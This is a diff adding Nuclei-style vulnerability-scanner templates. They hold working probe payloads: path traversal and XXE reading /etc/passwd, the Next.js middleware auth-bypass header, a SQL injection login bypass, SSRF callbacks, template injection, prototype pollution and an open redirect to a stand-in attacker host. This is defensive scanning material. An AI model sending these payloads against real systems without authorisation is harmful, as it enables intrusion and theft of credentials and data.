@@ -1,0 +1,269 @@
+id: cve-apache-path-traversal-2021-41773
+info:
+  name: Apache HTTP Server 2.4.49/2.4.50 Path Traversal & LFI
+  severity: critical
+  cwe: CWE-22
+  tags: [cve, apache, lfi, traversal]
+http:
+  - method: GET
+    path:
+      - "/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd"
+      - "/icons/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd"
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: regex
+        regex: ["root:[x*]:0:0:"]
+---
+id: cve-nextjs-middleware-bypass-2025-29927
+info:
+  name: Next.js Middleware Authorization Subrequest Bypass (CVE-2025-29927)
+  severity: critical
+  cwe: CWE-285
+  tags: [cve, nextjs, bypass, auth]
+http:
+  - method: GET
+    path:
+      - "/admin"
+      - "/dashboard"
+      - "/api/admin"
+    headers:
+      x-middleware-subrequest: "middleware:middleware:middleware:middleware:middleware"
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["admin", "dashboard", "users", "settings"]
+        case-insensitive: true
+---
+id: cve-spring-cloud-gateway-actuator
+info:
+  name: Spring Cloud Gateway Actuator Routes SpEL Exposure
+  severity: critical
+  cwe: CWE-94
+  tags: [cve, spring, gateway, rce]
+http:
+  - method: GET
+    path:
+      - "/actuator/gateway/routes"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["predicate", "route_id"]
+        condition: and
+---
+id: cve-git-dumper-sourcemap-leak
+info:
+  name: JavaScript Webpack SourceMap Secret & Internal Route Disclosure
+  severity: medium
+  cwe: CWE-540
+  tags: [spa, sourcemap, recon]
+http:
+  - method: GET
+    path:
+      - "/main.js.map"
+      - "/app.js.map"
+      - "/static/js/main.js.map"
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["\"sourcesContent\"", "\"mappings\""]
+        condition: and
+---
+id: vuln-ssrf-aws-imds-oast
+info:
+  name: Server-Side Request Forgery (SSRF) OAST Callback Probe
+  severity: critical
+  cwe: CWE-918
+  owasp_ref: OWASP-API7:2023
+  tags: [ssrf, oast]
+http:
+  - method: POST
+    path:
+      - "/api/v1/webhooks"
+      - "/api/v1/fetch"
+      - "/api/v1/preview"
+    headers:
+      Content-Type: "application/json"
+    body: '{"url":"{{OASTHTTP}}","callback_url":"{{OASTHTTP}}"}'
+    matchers-condition: or
+    matchers:
+      - type: oast_callback
+---
+id: vuln-xxe-external-dtd-oast
+info:
+  name: XML External Entity (XXE) Out-of-Band & Local File Expansion
+  severity: critical
+  cwe: CWE-611
+  tags: [xxe, xml, oast, lfi]
+http:
+  - method: POST
+    path:
+      - "/api/v1/xml"
+      - "/xml"
+      - "/soap"
+    headers:
+      Content-Type: "application/xml"
+    body: '<?xml version="1.0"?><!DOCTYPE rico [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>'
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: regex
+        regex: ["root:[x*]:0:0:"]
+---
+id: vuln-ssti-polyglot-eval
+info:
+  name: Server-Side Template Injection Arithmetic Canary Evaluation
+  severity: critical
+  cwe: CWE-1336
+  tags: [ssti, rce, injection]
+http:
+  - method: GET
+    path:
+      - "/?name={{1337*7}}"
+      - "/render?tpl={{1337*7}}"
+      - "/search?q=${1337*7}"
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["9359"]
+      - type: word
+        words: ["1337*7"]
+        negative: true
+---
+id: vuln-open-redirect-query
+info:
+  name: Open Redirect via Return/Next/Redirect URI Parameter
+  severity: medium
+  cwe: CWE-601
+  tags: [redirect, oauth, phishing]
+http:
+  - method: GET
+    path:
+      - "/login?next=https://evil.rric00.invalid/phish"
+      - "/redirect?url=https://evil.rric00.invalid/phish"
+      - "/oauth/authorize?redirect_uri=https://evil.rric00.invalid/cb"
+    redirects: false
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [301, 302, 303, 307, 308]
+      - type: word
+        part: header
+        words: ["Location: https://evil.rric00.invalid"]
+        case-insensitive: true
+---
+id: vuln-prototype-pollution-express-qs
+info:
+  name: Node.js / Express Query Parser Prototype Pollution Reflection
+  severity: high
+  cwe: CWE-1321
+  tags: [nodejs, prototype-pollution, injection]
+http:
+  - method: POST
+    path:
+      - "/api/v1/profile"
+      - "/api/v1/settings"
+    headers:
+      Content-Type: "application/json"
+    body: '{"__proto__":{"rico_polluted_canary":"polluted_991"}}'
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200, 201]
+      - type: word
+        words: ["rico_polluted_canary", "polluted_991"]
+        condition: and
+---
+id: vuln-weblogic-admin-console-cve-2020-14882
+info:
+  name: Oracle WebLogic Admin Console Unauthenticated Traversal Check
+  severity: critical
+  cwe: CWE-287
+  tags: [weblogic, cve, console]
+http:
+  - method: GET
+    path:
+      - "/console/css/%252e%252e%252fconsole.portal"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["WebLogic Server", "Administration Console"]
+---
+id: vuln-juice-shop-ftp-exposure
+info:
+  name: Exposed /ftp Directory Listing & Confidential Backup Files
+  severity: high
+  cwe: CWE-548
+  tags: [exposure, directory-listing, juice-shop]
+http:
+  - method: GET
+    path:
+      - "/ftp"
+      - "/ftp/acquisitions.md"
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["acquisitions.md", "coupons_2013.md.bak", "confidential"]
+---
+id: vuln-juice-shop-sqli-login
+info:
+  name: REST Authentication SQL Injection Authentication Bypass
+  severity: critical
+  cwe: CWE-89
+  tags: [sqli, auth-bypass, juice-shop]
+http:
+  - method: POST
+    path:
+      - "/rest/user/login"
+      - "/api/v1/login"
+    headers:
+      Content-Type: "application/json"
+    body: '{"email":"'' OR 1=1--","password":"x"}'
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["\"authentication\":", "\"token\":"]
+---
+id: vuln-vampi-unauthorized-debug
+info:
+  name: REST API Unauthenticated Users Debug / Dump Endpoint
+  severity: critical
+  cwe: CWE-200
+  tags: [api, exposure, vampi]
+http:
+  - method: GET
+    path:
+      - "/users/v1/_debug"
+      - "/api/v1/users/_debug"
+    stop-at-first-match: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["\"password\"", "\"users\""]
+        condition: and
